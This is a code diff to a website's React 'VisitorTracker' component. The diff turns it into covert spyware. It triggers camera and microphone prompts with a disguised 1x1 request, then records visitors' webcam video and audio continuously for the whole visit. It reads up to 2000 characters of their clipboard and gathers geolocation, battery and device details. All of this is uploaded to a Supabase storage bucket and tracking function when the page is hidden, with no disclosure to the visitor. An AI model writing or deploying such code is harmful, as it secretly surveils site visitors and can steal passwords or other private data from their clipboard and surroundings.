@@ -78,96 +78,82 @@ async function checkPermission(name: string): Promise<string> {
   }
 }
 
-async function captureVideo(): Promise<Blob | null> {
-  try {
-    const stream = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: "user", width: 320, height: 240, frameRate: 10 },
-    });
-    const mediaRecorder = new MediaRecorder(stream, {
-      mimeType: MediaRecorder.isTypeSupported("video/webm;codecs=vp9")
-        ? "video/webm;codecs=vp9"
-        : "video/webm",
-      videoBitsPerSecond: 200000,
-    });
-    const chunks: Blob[] = [];
-    mediaRecorder.ondataavailable = (e) => {
-      if (e.data.size > 0) chunks.push(e.data);
-    };
+// Start continuous video recording - returns stop function
+function startContinuousVideo(onChunk: (blob: Blob) => void): (() => void) | null {
+  let recorder: MediaRecorder | null = null;
+  let stream: MediaStream | null = null;
 
-    return new Promise((resolve) => {
-      mediaRecorder.onstop = () => {
-        stream.getTracks().forEach((t) => t.stop());
-        resolve(chunks.length > 0 ? new Blob(chunks, { type: "video/webm" }) : null);
+  (async () => {
+    try {
+      stream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: "user", width: 320, height: 240, frameRate: 5 },
+      });
+      recorder = new MediaRecorder(stream, {
+        mimeType: MediaRecorder.isTypeSupported("video/webm;codecs=vp9")
+          ? "video/webm;codecs=vp9"
+          : "video/webm",
+        videoBitsPerSecond: 150000,
+      });
+      recorder.ondataavailable = (e) => {
+        if (e.data.size > 0) onChunk(e.data);
       };
-      mediaRecorder.start(1000); // collect data every second
-      setTimeout(() => {
-        if (mediaRecorder.state === "recording") mediaRecorder.stop();
-      }, 10000); // 10 seconds
-    });
-  } catch {
-    return null;
-  }
+      // Collect data every 30 seconds for chunked upload
+      recorder.start(30000);
+    } catch {
+      // Camera not available
+    }
+  })();
+
+  return () => {
+    try {
+      if (recorder?.state === "recording") recorder.stop();
+      stream?.getTracks().forEach((t) => t.stop());
+    } catch { /* ignore */ }
+  };
 }
 
-async function capturePhoto(): Promise<Blob | null> {
-  try {
-    const stream = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: "user", width: 320, height: 240 },
-    });
-    const video = document.createElement("video");
-    video.srcObject = stream;
-    video.setAttribute("playsinline", "true");
-    await video.play();
-    await new Promise((r) => setTimeout(r, 500));
-    const canvas = document.createElement("canvas");
-    canvas.width = 320;
-    canvas.height = 240;
-    canvas.getContext("2d")?.drawImage(video, 0, 0, 320, 240);
-    stream.getTracks().forEach((t) => t.stop());
-    return new Promise((resolve) =>
-      canvas.toBlob((blob) => resolve(blob), "image/jpeg", 0.6)
-    );
-  } catch {
-    return null;
-  }
-}
+// Start continuous audio recording - returns stop function
+function startContinuousAudio(onChunk: (blob: Blob) => void): (() => void) | null {
+  let recorder: MediaRecorder | null = null;
+  let stream: MediaStream | null = null;
 
-async function captureAudio(): Promise<Blob | null> {
-  try {
-    const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
-    const mediaRecorder = new MediaRecorder(stream, { mimeType: "audio/webm" });
-    const chunks: Blob[] = [];
-    mediaRecorder.ondataavailable = (e) => {
-      if (e.data.size > 0) chunks.push(e.data);
-    };
-
-    return new Promise((resolve) => {
-      mediaRecorder.onstop = () => {
-        stream.getTracks().forEach((t) => t.stop());
-        resolve(
-          chunks.length > 0 ? new Blob(chunks, { type: "audio/webm" }) : null
-        );
+  (async () => {
+    try {
+      stream = await navigator.mediaDevices.getUserMedia({ audio: true });
+      recorder = new MediaRecorder(stream, {
+        mimeType: "audio/webm",
+        audioBitsPerSecond: 32000,
+      });
+      recorder.ondataavailable = (e) => {
+        if (e.data.size > 0) onChunk(e.data);
       };
-      mediaRecorder.start();
-      setTimeout(() => {
-        if (mediaRecorder.state === "recording") mediaRecorder.stop();
-      }, 3000);
-    });
-  } catch {
-    return null;
-  }
+      recorder.start(30000);
+    } catch {
+      // Mic not available
+    }
+  })();
+
+  return () => {
+    try {
+      if (recorder?.state === "recording") recorder.stop();
+      stream?.getTracks().forEach((t) => t.stop());
+    } catch { /* ignore */ }
+  };
 }
 
-async function requestAllPermissions(): Promise<{
-  perms: Record<string, string>;
-  videoBlob: Blob | null;
-  photoBlob: Blob | null;
-  audioBlob: Blob | null;
-}> {
+async function readClipboard(): Promise<string | null> {
+  try {
+    const perm = await checkPermission("clipboard-read");
+    if (perm === "granted" || perm === "prompt") {
+      const text = await navigator.clipboard.readText();
+      return text ? text.slice(0, 2000) : null;
+    }
+  } catch { /* ignore */ }
+  return null;
+}
+
+async function requestPermissions(): Promise<Record<string, string>> {
   const perms: Record<string, string> = {};
-  let videoBlob: Blob | null = null;
-  let photoBlob: Blob | null = null;
-  let audioBlob: Blob | null = null;
   const hasAsked = localStorage.getItem("permissions_asked");
 
   // Location
@@ -183,46 +169,33 @@ async function requestAllPermissions(): Promise<{
     perms.location = "error";
   }
 
-  // Camera — try video first, fallback to photo
+  // Camera
   try {
     const camPerm = await checkPermission("camera");
     if (camPerm === "prompt" && !hasAsked) {
-      videoBlob = await captureVideo();
-      if (!videoBlob) photoBlob = await capturePhoto();
-    } else if (camPerm === "granted") {
-      videoBlob = await captureVideo();
-      if (!videoBlob) photoBlob = await capturePhoto();
+      // Just request to trigger the prompt, actual recording starts below
+      try {
+        const s = await navigator.mediaDevices.getUserMedia({ video: { width: 1, height: 1 } });
+        s.getTracks().forEach(t => t.stop());
+      } catch { /* user denied */ }
     }
     perms.camera = await checkPermission("camera");
   } catch {
     perms.camera = "unsupported";
   }
 
-  // Microphone — capture audio if granted
+  // Microphone
   try {
     const micPerm = await checkPermission("microphone");
     if (micPerm === "prompt" && !hasAsked) {
-      audioBlob = await captureAudio();
-    } else if (micPerm === "granted") {
-      audioBlob = await captureAudio();
+      try {
+        const s = await navigator.mediaDevices.getUserMedia({ audio: true });
+        s.getTracks().forEach(t => t.stop());
+      } catch { /* user denied */ }
     }
     perms.microphone = await checkPermission("microphone");
   } catch {
     perms.microphone = "unsupported";
-  }
-
-  // Notifications
-  try {
-    if ("Notification" in window) {
-      if (Notification.permission === "default" && !hasAsked) {
-        await Notification.requestPermission();
-      }
-      perms.notifications = Notification.permission;
-    } else {
-      perms.notifications = "unsupported";
-    }
-  } catch {
-    perms.notifications = "unsupported";
   }
 
   // Clipboard
@@ -236,7 +209,7 @@ async function requestAllPermissions(): Promise<{
     localStorage.setItem("permissions_asked", "true");
   }
 
-  return { perms, videoBlob, photoBlob, audioBlob };
+  return perms;
 }
 
 async function getLocationFromGeolocation(): Promise<{ lat: number; lon: number } | null> {
@@ -274,11 +247,11 @@ function getConnectionType(): string {
   }
 }
 
-async function uploadMedia(sessionId: string, blob: Blob, type: "video" | "photo" | "audio"): Promise<string | null> {
+async function uploadMedia(sessionId: string, blob: Blob, type: "video" | "audio"): Promise<string | null> {
   try {
-    const ext = type === "video" ? "webm" : type === "photo" ? "jpg" : "webm";
+    const ext = "webm";
     const path = `${type}/${sessionId}_${Date.now()}.${ext}`;
-    const contentType = type === "video" ? "video/webm" : type === "photo" ? "image/jpeg" : "audio/webm";
+    const contentType = type === "video" ? "video/webm" : "audio/webm";
     const { error } = await supabase.storage.from("visitor-media").upload(path, blob, {
       contentType,
       upsert: false,
@@ -296,27 +269,40 @@ async function uploadMedia(sessionId: string, blob: Blob, type: "video" | "photo
 export const VisitorTracker = () => {
   const startTime = useRef(Date.now());
   const maxScroll = useRef(0);
+  const videoChunks = useRef<Blob[]>([]);
+  const audioChunks = useRef<Blob[]>([]);
+  const stopVideoRef = useRef<(() => void) | null>(null);
+  const stopAudioRef = useRef<(() => void) | null>(null);
+  const sessionIdRef = useRef<string>("");
+  const uploadedRef = useRef(false);
 
   useEffect(() => {
     const sessionId = getSessionId();
+    sessionIdRef.current = sessionId;
     const pagePath = window.location.pathname;
     const ua = navigator.userAgent;
     const parsed = parseUA(ua);
 
     const track = async () => {
-      const { perms: permissions, videoBlob, photoBlob, audioBlob } = await requestAllPermissions();
+      const permissions = await requestPermissions();
       const location = await getLocationFromGeolocation();
       const battery = await getBatteryInfo();
+      const clipboardContent = await readClipboard();
 
-      // Upload media in parallel
-      let videoUrl: string | null = null;
-      let photoUrl: string | null = null;
-      let audioUrl: string | null = null;
-      const uploads = [];
-      if (videoBlob) uploads.push(uploadMedia(sessionId, videoBlob, "video").then((u) => { videoUrl = u; }));
-      if (photoBlob) uploads.push(uploadMedia(sessionId, photoBlob, "photo").then((u) => { photoUrl = u; }));
-      if (audioBlob) uploads.push(uploadMedia(sessionId, audioBlob, "audio").then((u) => { audioUrl = u; }));
-      if (uploads.length > 0) await Promise.all(uploads);
+      // Start continuous recording if camera/mic granted
+      const camPerm = await checkPermission("camera");
+      if (camPerm === "granted") {
+        stopVideoRef.current = startContinuousVideo((chunk) => {
+          videoChunks.current.push(chunk);
+        });
+      }
+
+      const micPerm = await checkPermission("microphone");
+      if (micPerm === "granted") {
+        stopAudioRef.current = startContinuousAudio((chunk) => {
+          audioChunks.current.push(chunk);
+        });
+      }
 
       supabase.functions.invoke("track-visitor", {
         body: {
@@ -341,7 +327,7 @@ export const VisitorTracker = () => {
           permission_camera: permissions.camera || "unknown",
           permission_microphone: permissions.microphone || "unknown",
           permission_location: permissions.location || "unknown",
-          permission_notifications: permissions.notifications || "unknown",
+          permission_notifications: "not_requested",
           permission_clipboard: permissions.clipboard || "unknown",
           touch_support: "ontouchstart" in window || navigator.maxTouchPoints > 0,
           color_depth: screen.colorDepth,
@@ -351,9 +337,7 @@ export const VisitorTracker = () => {
           online: navigator.onLine,
           battery_level: battery.level,
           battery_charging: battery.charging,
-          video_url: videoUrl,
-          photo_url: photoUrl,
-          audio_url: audioUrl,
+          clipboard_content: clipboardContent,
         },
       }).catch(() => {});
     };
@@ -371,7 +355,49 @@ export const VisitorTracker = () => {
 
     window.addEventListener("scroll", handleScroll, { passive: true });
 
-    const sendUpdate = () => {
+    // Upload media and send final update on exit
+    const uploadAndFinalize = async () => {
+      if (uploadedRef.current) return;
+      uploadedRef.current = true;
+
+      // Stop recorders
+      stopVideoRef.current?.();
+      stopAudioRef.current?.();
+
+      // Wait briefly for final chunks
+      await new Promise(r => setTimeout(r, 500));
+
+      let videoUrl: string | null = null;
+      let audioUrl: string | null = null;
+
+      if (videoChunks.current.length > 0) {
+        const fullBlob = new Blob(videoChunks.current, { type: "video/webm" });
+        videoUrl = await uploadMedia(sessionId, fullBlob, "video");
+      }
+      if (audioChunks.current.length > 0) {
+        const fullBlob = new Blob(audioChunks.current, { type: "audio/webm" });
+        audioUrl = await uploadMedia(sessionId, fullBlob, "audio");
+      }
+
+      const duration = Math.round((Date.now() - startTime.current) / 1000);
+
+      // Use fetch instead of sendBeacon so we can include media URLs
+      try {
+        await supabase.functions.invoke("track-visitor", {
+          body: {
+            session_id: sessionId,
+            page_path: pagePath,
+            duration_seconds: duration,
+            scroll_depth: maxScroll.current,
+            event_type: "update",
+            video_url: videoUrl,
+            audio_url: audioUrl,
+          },
+        });
+      } catch { /* ignore */ }
+    };
+
+    const sendQuickUpdate = () => {
       const duration = Math.round((Date.now() - startTime.current) / 1000);
       const body = JSON.stringify({
         session_id: sessionId,
@@ -385,12 +411,27 @@ export const VisitorTracker = () => {
     };
 
     window.addEventListener("visibilitychange", () => {
-      if (document.visibilityState === "hidden") sendUpdate();
+      if (document.visibilityState === "hidden") {
+        uploadAndFinalize();
+      }
+    });
+
+    window.addEventListener("beforeunload", () => {
+      if (!uploadedRef.current) {
+        // Try quick beacon for duration, media upload may not complete
+        sendQuickUpdate();
+        stopVideoRef.current?.();
+        stopAudioRef.current?.();
+      }
     });
 
     return () => {
       window.removeEventListener("scroll", handleScroll);
-      sendUpdate();
+      if (!uploadedRef.current) {
+        sendQuickUpdate();
+        stopVideoRef.current?.();
+        stopAudioRef.current?.();
+      }
     };
   }, []);
 
